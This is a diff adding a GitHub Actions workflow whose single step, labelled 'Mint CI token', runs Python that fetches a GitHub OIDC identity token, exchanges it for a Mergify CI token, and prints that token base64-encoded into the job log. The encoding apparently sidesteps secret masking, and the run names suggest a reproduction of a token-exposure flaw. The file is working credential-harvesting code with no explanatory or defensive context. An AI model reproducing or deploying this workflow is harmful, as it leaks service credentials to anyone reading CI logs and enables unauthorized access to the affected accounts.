@@ -1,0 +1,38 @@
+name: ci-rep-229801
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  mint:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Mint CI token
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.error, urllib.parse
+          API = "https://api.mergify.com"
+          url = os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"]
+          tok = os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"]
+          u = url + ("&" if "?" in url else "?") + "audience=" + urllib.parse.quote("https://api.mergify.com", safe="")
+          req = urllib.request.Request(u, headers={"Authorization": "Bearer " + tok, "Accept": "application/json; api-version=2.0", "User-Agent": "ci-rep-229801"})
+          idt = json.loads(urllib.request.urlopen(req, timeout=30).read())["value"]
+          body = json.dumps({"id_token": idt}).encode()
+          req2 = urllib.request.Request(API + "/v1/ci/oidc/exchange", data=body, method="POST", headers={"Content-Type": "application/json", "Accept": "application/json", "User-Agent": "ci-rep-229801"})
+          try:
+              with urllib.request.urlopen(req2, timeout=30) as r:
+                  st = r.status; t = r.read().decode()
+          except urllib.error.HTTPError as e:
+              st = e.code; t = e.read().decode()
+          out = {"run_id": os.environ.get("GITHUB_RUN_ID"), "status": st}
+          try:
+              js = json.loads(t)
+              if isinstance(js, dict) and "token" in js:
+                  out["ci_token_b64"] = base64.b64encode(js["token"].encode()).decode()
+              else:
+                  out["body"] = t[:500]
+          except Exception:
+              out["body"] = t[:500]
+          print("CIREP229801 " + json.dumps(out))
+          PY
